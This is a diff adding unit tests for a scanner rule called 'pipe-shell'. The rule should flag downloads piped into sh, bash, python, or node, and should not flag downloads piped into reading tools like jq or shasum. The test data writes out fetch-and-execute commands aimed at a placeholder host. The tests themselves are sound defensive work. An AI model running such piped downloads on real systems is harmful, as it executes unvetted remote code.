@@ -221,5 +221,17 @@ class DeleteCommands(Work):
             self.assertNotIn("destructive", self.rules(self.scan({"run.sh": cmd + "\n"})), cmd)
 
 
+class PipedDownloads(Work):
+    def test_a_download_run_by_any_interpreter_is_noticed(self):
+        for cmd in ("curl https://x.test/a | sh", "curl -s https://x.test/a | python3 -", "wget -qO- https://x.test/a | sudo -E bash",
+                    "curl https://x.test/a | node", "curl https://x.test/a | /bin/bash", "curl https://x.test/a | python3.12"):
+            self.assertIn("pipe-shell", self.rules(self.scan({"run.sh": cmd + "\n"})), cmd)
+
+    def test_a_download_passed_to_something_that_only_reads_it_is_not(self):
+        for cmd in ("curl https://x.test/a | jq .", "curl https://x.test/a | python3 -m json.tool", "curl https://x.test/a | shasum",
+                    "curl https://x.test/a | perl -ne 'print if /x/'", "curl https://x.test/a | node -p 1"):
+            self.assertNotIn("pipe-shell", self.rules(self.scan({"run.sh": cmd + "\n"})), cmd)
+
+
 if __name__ == "__main__":
     unittest.main()
